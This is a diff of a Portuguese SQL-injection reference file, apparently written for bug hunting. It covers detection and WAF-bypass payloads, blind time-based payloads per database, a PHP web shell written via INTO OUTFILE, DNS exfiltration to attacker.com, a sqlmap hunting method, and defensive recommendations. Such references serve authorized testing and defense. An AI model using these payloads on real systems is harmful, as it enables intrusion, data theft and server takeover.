@@ -10,9 +10,11 @@ vrt_id: "injection.sql_injection"
 ---
 
 ## Summary
+
 Entrada do usuário é concatenada em consultas SQL, permitindo alterar a lógica da query, extrair o banco inteiro, modificar dados e, em alguns casos, executar comandos no sistema operacional.
 
 ## Description
+
 SQL injection ocorre quando dados controlados pelo usuário são interpretados como código SQL. Pode ser:
 
 - **In-band (clássico):** erros, `UNION` ou boolean refletem dados na resposta.
@@ -25,6 +27,7 @@ SQL injection ocorre quando dados controlados pelo usuário são interpretados c
 A falha aparece em filtros, ordenação, paginação, login, busca, relatórios e APIs. ORMs não protegem automaticamente se houver `createNativeQuery`, `Raw`, `whereRaw`, `$queryRawUnsafe` ou concatenação.
 
 ## Impact
+
 - Dump de bancos inteiros: credenciais, PII, cartões, tokens.
 - Alteração/exclusão de dados e fraude.
 - Bypass de autenticação e escalada de privilégios.
@@ -33,6 +36,7 @@ A falha aparece em filtros, ordenação, paginação, login, busca, relatórios 
 - Impacto CRITICAL.
 
 ## Payloads and Bypasses
+
 ```sql
 -- Detecção
 '
@@ -84,6 +88,7 @@ admin' #
 ```
 
 WAF bypass:
+
 ```sql
 -- Comentários inline e fragmentação
 ' UN/**/ION SEL/**/ECT NULL-- -
@@ -111,6 +116,7 @@ CHAR(39)||CHAR(79)||CHAR(82)
 ```
 
 Blind SQLi avancado (por DBMS):
+
 ```sql
 -- MySQL (time-based avancado)
 0'XOR(if(now()=sysdate(),sleep(5),0))XOR'Z
@@ -148,6 +154,7 @@ DBMS_LOCK.SLEEP(25);
 Casos reais e mentalidade de ataque (RWBH): Yahoo (busca/filtros) e Uber (APIs internas) mostram injeção em `ORDER BY`, filtros e relatórios, não apenas no login; o atacante começa por erros e boolean, depois time-based e UNION.
 
 ## Target Context (Crawler Hints)
+
 - **Parâmetros comuns:** `id`, `q`, `search`, `query`, `category`, `sort`, `order`, `filter`, `username`, `password`, `email`, `page`, `limit`, `offset`, `report`, `date`, `status`.
 - **Paths comuns:** `/api/*`, `/login`, `/search`, `/products`, `/reports`, `/admin`, `/graphql`, `/export`, `/filter`.
 - **Sinais:** erros SQL; diferença de resposta entre `1=1` e `1=2`; atraso com `SLEEP`; `ORDER BY` com erro; parâmetros numéricos sem validação.
@@ -172,6 +179,7 @@ Casos reais e mentalidade de ataque (RWBH): Yahoo (busca/filtros) e Uber (APIs i
 Fonte: cvelistV5 (MITRE CVE List v5 dataset)
 
 ## Escalation Techniques
+
 - **Exfiltrar schema do banco:** usar `information_schema.tables`, `information_schema.columns` (MySQL/Postgres) ou `sys.tables` (MSSQL) para mapear toda a estrutura e depois extrair tabelas de interesse (credenciais, tokens, PII).
 - **Obter web shell:** em MySQL com `FILE` privilege, escrever payload PHP via `UNION SELECT '<?php system($_GET["c"]); ?>' INTO OUTFILE '/var/www/html/shell.php'` e acessar via browser.
 - **Extrair via out-of-band:** quando blind, usar `SELECT ... INTO OUTFILE` para gravar dados no web root ou exfiltrar via DNS (`LOAD_FILE(CONCAT('\\\\',query,'.attacker.com\\a'))` em MySQL, `copy ... to program` em Postgres).
@@ -180,6 +188,7 @@ Fonte: cvelistV5 (MITRE CVE List v5 dataset)
 - **Combinar com NoSQL:** aplicacoes com MongoDB podem ser vulneraveis a `{$ne: ""}` para bypass de auth e `$where` para execucao de JS arbitrario no servidor.
 
 ## Hunting Methodology
+
 1. Mapear todos os endpoints que aceitam entrada do usuario e resultam em consultas ao banco -- forms de login, busca, filtros, ordenacao, paginacao, relatorios, APIs REST/GraphQL.
 2. Inserir `'` (single quote) em cada campo e observar erros, mudancas de comportamento ou anomalias. Se a aplicacao tratar `'` como dado puro, nao ha injecao.
 3. Para deteccao classica (in-band): testar `UNION SELECT NULL--` incrementando colunas ate a query funcionar; usar `@@version`, `version()`, `v$version` para identificar o SGBD.
@@ -189,6 +198,7 @@ Fonte: cvelistV5 (MITRE CVE List v5 dataset)
 7. Automatizar com sqlmap apos confirmar injecao manual -- usar `--technique=BEUST` para cobrir todos os vetores.
 
 ## False Positive Indicators
+
 - Aplicacao retorna erro generico (ex.: "invalid input") sem evidencia de parse SQL -- pode ser validacao de formato, nao injecao.
 - `' OR 1=1` retorna mesma resposta que `' OR 1=2` -- indica que a entrada nao e interpretada como SQL.
 - Erro de banco aparece mas e tratado (status 400/422 com mensagem generica, sem stack trace ou detalhes internos) -- pode indicar sanitizacao adequada.
@@ -196,19 +206,23 @@ Fonte: cvelistV5 (MITRE CVE List v5 dataset)
 - Tempo de resposta varia por carga do servidor, nao por payload -- repetir time-based 3+ vezes e comparar com baseline para confirmar causalidade.
 
 ## Recommendation
+
 1. Usar queries parametrizadas/prepared statements em todas as consultas, incluindo `IN`, `ORDER BY`, `LIMIT` e relatórios.
+
 ```java
 PreparedStatement ps = conn.prepareStatement("SELECT * FROM users WHERE email = ?");
 ps.setString(1, email);
 ```
-2. Nunca concatenar entrada em SQL; evitar `createNativeQuery`, `whereRaw`, `$queryRawUnsafe`, `exec` e ORMs sem bind.
-3. Para identificadores (colunas/tabelas), usar allowlist de valores, não bind (não é possível parametrizar identificadores).
-4. Aplicar least privilege no usuário do banco; remover `FILE`, `xp_cmdshell`, `COPY ... PROGRAM`, `LOAD_FILE` e permissões de DDL desnecessárias.
-5. Usar ORM com bind e validação de tipos; nunca desabilitar escaping.
-6. Implementar WAF como defesa em profundidade, mas não como correção.
-7. Mascarar erros de banco e não retornar stack traces.
-8. Auditar queries e alertar sobre padrões (`UNION`, `SLEEP`, comentários) e picos de erro.
-9. Testar com sqlmap em ambiente autorizado e cobrir regressão com testes que tentem payloads clássicos.
+
+1. Nunca concatenar entrada em SQL; evitar `createNativeQuery`, `whereRaw`, `$queryRawUnsafe`, `exec` e ORMs sem bind.
+2. Para identificadores (colunas/tabelas), usar allowlist de valores, não bind (não é possível parametrizar identificadores).
+3. Aplicar least privilege no usuário do banco; remover `FILE`, `xp_cmdshell`, `COPY ... PROGRAM`, `LOAD_FILE` e permissões de DDL desnecessárias.
+4. Usar ORM com bind e validação de tipos; nunca desabilitar escaping.
+5. Implementar WAF como defesa em profundidade, mas não como correção.
+6. Mascarar erros de banco e não retornar stack traces.
+7. Auditar queries e alertar sobre padrões (`UNION`, `SLEEP`, comentários) e picos de erro.
+8. Testar com sqlmap em ambiente autorizado e cobrir regressão com testes que tentem payloads clássicos.
 
 ## Sources
+
 - Colecao de payloads Blind SQLi (blindsqli.txt) -- 96 payloads cobrindo time-based (MySQL/PostgreSQL/MSSQL/Oracle), boolean-based e comment bypass.
